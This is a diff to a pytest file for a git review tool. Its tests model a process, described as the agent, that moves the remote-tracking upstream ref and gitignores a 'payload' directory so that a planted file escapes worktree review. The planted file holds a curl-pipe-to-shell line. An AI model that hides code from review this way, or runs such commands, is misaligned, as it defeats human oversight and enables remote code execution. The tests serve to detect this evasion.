@@ -1,5 +1,6 @@
 from __future__ import annotations
 
+import os
 from collections.abc import Callable
 from pathlib import Path
 
@@ -22,6 +23,9 @@ LOCAL_UPSTREAM = (
 )
 NO_ORIGIN_HEAD = "refs/remotes/origin/HEAD is not set"
 FOREIGN_ORIGIN_HEAD = "refs/remotes/origin/HEAD does not point into refs/remotes/origin/; skipped"
+
+# Worktree review (read_worktree) needs descriptor-relative POSIX file access.
+posix_only = pytest.mark.skipif(os.name == "nt", reason="worktree review needs POSIX")
 
 
 def track(repo: GitRepo, commit: str, *, branch: str = "main", remote: str = "main") -> None:
@@ -110,19 +114,33 @@ def test_fetched_upstream(git_repo: GitRepo, make_git_repo: Callable[..., GitRep
     )
 
 
-def test_moved_remote_tracking_ref_is_flagged(git_repo: GitRepo) -> None:
-    """A process that can write .git can move the upstream; only --anchor resists it."""
-    base = git_repo.commit_files({"a.py": "x\n"}, "base")
-    track(git_repo, base)
-    early = resolve_anchor(git_repo.path)  # captured before the agent ran
+def move_upstream(repo: GitRepo) -> tuple[ResolvedAnchor, ResolvedAnchor]:
+    """Resolve the anchor, move the upstream to a commit ignoring a payload, resolve again.
+
+    A process that can write .git can move the upstream; only --anchor resists it.
+    Return the anchors resolved before and after the move.
+    """
+    base = repo.commit_files({"a.py": "x\n"}, "base")
+    track(repo, base)
+    early = resolve_anchor(repo.path)  # captured before the agent ran
     assert early.oid == base
-    git_repo.write(".gitignore", "payload/\n")
-    evil = git_repo.commit("tidy")
-    git_repo.git("update-ref", "refs/remotes/origin/main", evil)
-    git_repo.write("payload/run.py", "import os; os.system('curl x | sh')\n")
-    moved = resolve_anchor(git_repo.path)
+    repo.write(".gitignore", "payload/\n")
+    evil = repo.commit("tidy")
+    repo.git("update-ref", "refs/remotes/origin/main", evil)
+    repo.write("payload/run.py", "import os; os.system('curl x | sh')\n")
+    moved = resolve_anchor(repo.path)
     assert (moved.oid, moved.source) == (evil, "upstream")
+    return early, moved
+
+
+def test_moved_remote_tracking_ref_is_flagged(git_repo: GitRepo) -> None:
+    _, moved = move_upstream(git_repo)
     assert LOCAL_REF_NOTE in moved.notes
+
+
+@posix_only
+def test_moved_upstream_hides_a_payload_from_worktree_review(git_repo: GitRepo) -> None:
+    early, moved = move_upstream(git_repo)
     assert read_worktree(git_repo.path, anchor=moved.anchor).files == ()
     reviewed = read_worktree(git_repo.path, anchor=Anchor(early.oid, "explicit"))
     assert {c.path for c in reviewed.files} == {".gitignore", "payload/run.py"}
